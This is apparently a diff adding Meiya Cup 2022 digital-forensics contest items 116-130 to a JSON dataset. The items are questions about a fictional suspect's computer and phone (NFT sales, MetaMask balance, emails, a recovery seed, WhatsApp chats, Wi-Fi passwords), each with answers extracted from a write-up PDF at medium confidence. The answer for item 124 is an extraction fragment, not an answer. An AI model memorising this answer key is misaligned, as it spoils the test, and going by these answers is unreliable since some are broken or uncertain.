+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第116题",
+      "number": 116,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 朗尼在什么日期时间把计算机中创建的非同质化通证 (NFT) 放售? (以时区UTC+8回答) (2 分) A. 2022-10-07 14:47时 B. 2022-10-07 14:49时 C. 2022-10-07 14:52时 D. 2022-10-07 14:54时",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第117题",
+      "number": 117,
+      "points": 0,
+      "category": "mobile",
+      "question": "[多选题] 朗尼的手机里，有什么应用程序与将黑钱 (比特币) 转换成另一加密货币的地址有关? (2分) A. Metamask B. Opensea C. Safepal D. YouTube",
+      "answer": "AB",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第118题",
+      "number": 118,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题] 朗尼的手机里，于2022-10-07，15:07时至15:08时做过什么动作? (以时区UTC+8回答) (2 分) A. 登录 ‘Metamask’ B. 登录 ‘Opensea’ C. 屏幕截图 (Screen Capture) D. 登录 ‘YouTube’",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第119题",
+      "number": 119,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 承上题，从这个动作中能找到什么资讯? (1分) A. Opensea.io B. Ethereum Main Network C. Your purchase is complete D. Subtotal = 0.0253 ETH E. Good Luck",
+      "answer": "ABCDE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第120题",
+      "number": 120,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 在朗尼的计算机旁找到 ‘MetaMask’ 的密码是 ‘opensea741’，找出朗尼计算机里的 ‘MetaMask’ 中有多少加密货币余额? (不要输入 ‘.’，以阿拉伯数字回答，如 0.137 需回答 0137) (2分)",
+      "answer": "00247",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第121题",
+      "number": 121,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 朗尼的计算机曾用什么电邮地址登录电邮帐号? (不要输入答案中的 ‘@’ 及 ‘.’，以大写英文 及阿拉伯数字回答，如 name@mail.com，需回答 NAMEMAILCOM) (1分)",
+      "answer": "ROONEYCHAN19830801GMAILCOM",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第122题",
+      "number": 122,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 什么电邮账号曾接收过上述电邮地址发送的电邮？（不要输入答案中的 ‘@’ 及 ‘.’，以大写 英文及阿拉伯数字回答，如 name@mail.com，需回答 NAMEMAILCOM） (1分)",
+      "answer": "KINGHOO0W0GMAILCOM",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第123题",
+      "number": 123,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题]承上题，上述的电邮附件包含哪些类型的档案? (3分) A. pdf B. doc C. png D. txt E. jpg",
+      "answer": "DE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第124题",
+      "number": 124,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 上述电邮附件里的文件，被遮蔽的英文单字是什么? (以大写英文回答) (3分)",
+      "answer": "图片如下，结尾大概是each：",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第125题",
+      "number": 125,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题]根据上述电邮附件里找到的回复种子 (Recovery Seed)，计算朗尼在 ‘MetaMask’ 使用的 以太币 (Ethereum) 地址。 (提示： BIP-44 derivation path = m/44’/60’/0’/0/0) (以大写英文及阿拉 伯数字回答) (3分)",
+      "answer": "0X2AAEAB9592B749CE6355ED19D048F86F5EA5D819",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第126题",
+      "number": 126,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题]在2022年9月28日18时51分 (UTC+8)，朗尼曾经在手机用WhatsApp与王景浩对话，语句 [有灯，风扇经常在转]， 回复这句话的相关语句是什么? (1分) A. 你有推介吗? B. 我之前放在你家的机械运作正常吗? C. 有灯号 风扇有转动? D. 帅吗?",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第127题",
+      "number": 127,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题] 朗尼通过手机相约王景浩于10月15日到哪一个地区食晚饭? (1分) A. 荃湾 B. 湾仔 C. 九龙城 D. 九龙塘",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第128题",
+      "number": 128,
+      "points": 0,
+      "category": "mobile",
+      "question": "[填空题] 朗尼手机的 ‘WhatsApp’ 号码是什么? ( 号 码 ) @s.whatsapp.net? (以阿拉伯数字回答) (1 分)",
+      "answer": "85259814785",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第129题",
+      "number": 129,
+      "points": 0,
+      "category": "mobile",
+      "question": "[多选题]朗尼的手机曾连接以下哪一个WIFI网络? (2分) A. taiiphone B. rooneyhome C. Function Room D. TP-Link",
+      "answer": "AC",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第130题",
+      "number": 130,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题]朗尼的手机曾连接WIFI [SSID: faifai], 它的登录密码是什么 ? (2分) A. abcd5678 B. aaaa0000 C. rooney111 D. rdfu1234",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    }
+  ]
+}
